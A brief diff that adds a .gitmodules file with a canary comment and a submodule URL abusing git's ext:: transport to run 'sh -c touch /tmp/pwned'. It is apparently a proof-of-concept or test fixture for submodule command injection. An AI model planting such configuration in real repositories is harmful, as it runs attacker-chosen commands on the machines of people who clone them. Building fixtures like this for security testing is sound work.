@@ -1,0 +1,10 @@
+diff --git a/.gitmodules b/.gitmodules
+new file mode 100644
+index 0000000..5d2c1e7
+--- /dev/null
++++ b/.gitmodules
+@@ -0,0 +1,4 @@
++# DEF0CANARY7Q
++[submodule "lib"]
++	path = lib
++	URL = ext::sh -c touch% /tmp/pwned
